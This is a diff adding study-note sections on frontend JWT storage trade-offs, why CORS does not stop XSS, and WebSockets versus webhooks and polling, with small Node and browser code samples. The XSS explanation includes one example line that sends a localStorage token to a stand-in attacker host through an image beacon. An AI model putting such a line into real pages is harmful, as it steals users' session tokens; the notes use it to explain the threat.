@@ -127,5 +127,98 @@ WHERE cl.check_id = :log_id
 
 ---
 
-## 8. API Endpoints & Request Extraction Reference
+## 9. Frontend JWT Storage & Security: localStorage vs. httpOnly Cookies vs. In-Memory
+
+### The Core Threat Model: XSS vs. CSRF
+
+| Storage Mechanism | Vulnerable to XSS? | Vulnerable to CSRF? | Survives Page Refresh? | Implementation Complexity |
+| :--- | :--- | :--- | :--- | :--- |
+| **`localStorage` / `sessionStorage`** | ⚠️ **Yes** (Any JS can read `localStorage.getItem()`) | 🛡️ **No** (Must be manually added to headers) | Yes | Lowest (Simple Bearer headers) |
+| **`httpOnly` Cookie** | 🛡️ **No** (JS cannot access cookie) | ⚠️ **Yes** (Browser auto-attaches cookie) | Yes | Medium (Requires `SameSite` & CORS credentials) |
+| **In-Memory (React State) + Refresh Cookie** | 🛡️ **No** (Access token never touches disk) | 🛡️ **Protected** (Refresh endpoint uses CSRF checks) | Requires silent refresh on load | High (Industry standard for high-security apps) |
+
+### Real-World Analogy
+* **`localStorage` (Cash in your pocket)**: Easy to grab and spend anywhere, but if a pickpocket reaches in (XSS), it's gone immediately.
+* **`httpOnly` Cookie (Company ID badge attached to your shirt)**: Nobody can take it off your shirt (no XSS theft), but whenever you walk through a door (a link clicked on any website), the door reads your badge and opens automatically unless you have a guard checking you intended to visit (CSRF protection).
+
+### Common Interview Misconception: "Does CORS protect against XSS?"
+* **Answer: NO.**
+* **CORS (Cross-Origin Resource Sharing)**:
+  * A browser policy that controls whether *other websites* (`evil.com`) can read HTTP responses from your API.
+  * *Analogy*: A security guard at your building entrance checking outside visitors.
+* **XSS (Cross-Site Scripting)**:
+  * Malicious JavaScript executing *inside your own origin* (`app.com`).
+  * Since the script runs directly inside your origin, it has full access to `localStorage.getItem('token')`.
+  * To steal it, the attacker does not need CORS permissions; they can simply send an image beacon (`new Image().src = 'https://attacker.com/steal?token=' + token`).
+  * *Analogy*: An impostor who is already inside your office sitting at your desk. The door guard cannot stop them from opening your desk drawer.
+
+---
+
+## 10. WebSockets vs. Webhooks vs. HTTP Polling (System Design Reference)
+
+### Core Distinction & Comparison
+
+| Concept | What It Is | Connection Lifecycle | Primary Direction | Best Use Case |
+| :--- | :--- | :--- | :--- | :--- |
+| **HTTP Polling** | Client repeatedly asks server: *"Any updates yet?"* | Opens and closes a standard HTTP connection every $N$ seconds | Client ➔ Server | Simple dashboards, low-frequency updates (e.g. every 15–60s) |
+| **WebSocket** (`ws://`) | A continuous, persistent **two-way (bi-directional)** open pipe between Browser and Server | Single persistent TCP connection kept alive indefinitely | Client ⇄ Server | Real-time chat, collaborative docs, live stock tickers, sub-second telemetry |
+| **Webhook** | An automated **HTTP POST callback** sent from Server A to Server B when an event occurs | One-off HTTP request triggered on demand | Server ➔ Server | Third-party alerts (Slack/Discord pings on downtime, Stripe payment receipts) |
+
+### Real-World Analogy
+* **HTTP Polling (Checking your physical mailbox every 5 minutes)**: You walk out to your mailbox every 5 minutes to see if a letter arrived. Most trips are empty (wasted effort), but it requires zero special setup.
+* **WebSocket (An open phone call)**: You dial someone and leave the phone line open. Either person can speak instantly at any millisecond with zero dialing overhead.
+* **Webhook (A text notification / pager message)**: You give the post office your phone number and say: *"Don't make me check the mailbox — send an SMS to my server whenever a parcel arrives."*
+
+### How WebSockets Work Under the Hood: The HTTP 101 Handshake
+
+```
+Browser                                               Server
+   │                                                     │
+   │─── 1. HTTP GET (Headers: Upgrade: websocket) ──────►│
+   │◄── 2. HTTP 101 Switching Protocols ─────────────────│
+   │                                                     │
+   │═════════════════ PERSISTENT TCP PIPE ═══════════════│
+   │                                                     │
+   │─── 3. Client sends raw frame ("Hello") ────────────►│ (No HTTP headers!)
+   │◄── 4. Server pushes raw frame ("Ping complete: 200")│ (Server pushes instantly)
+   │                                                     │
+```
+
+#### Minimal Code Example:
+
+**Backend (Node.js using `ws`):**
+```javascript
+const { WebSocketServer } = require('ws');
+const wss = new WebSocketServer({ port: 8080 });
+
+wss.on('connection', (socket) => {
+  console.log('Client connected!');
+  
+  // Send data to client anytime:
+  socket.send(JSON.stringify({ type: 'STATUS', message: 'Connected to live stream' }));
+
+  // Listen for messages from client:
+  socket.on('message', (msg) => {
+    console.log('Received from browser:', msg.toString());
+  });
+});
+```
+
+**Frontend (Native Browser JavaScript — zero npm libraries needed!):**
+```javascript
+const ws = new WebSocket('ws://localhost:8080');
+
+ws.onopen = () => {
+  ws.send(JSON.stringify({ action: 'SUBSCRIBE', monitorId: 1 }));
+};
+
+ws.onmessage = (event) => {
+  const data = JSON.parse(event.data);
+  console.log('Live update from server:', data);
+};
+```
+
+---
+
+## 11. API Endpoints & Request Extraction Reference
 * For the full request extraction cheat-sheet (`req.body`, `req.params`, `req.user`, `req.query`) and endpoint summary tables, see [endpoints_cheat_sheet.md](file:///Users/sjw/Documents/API_monitor/endpoints_cheat_sheet.md).
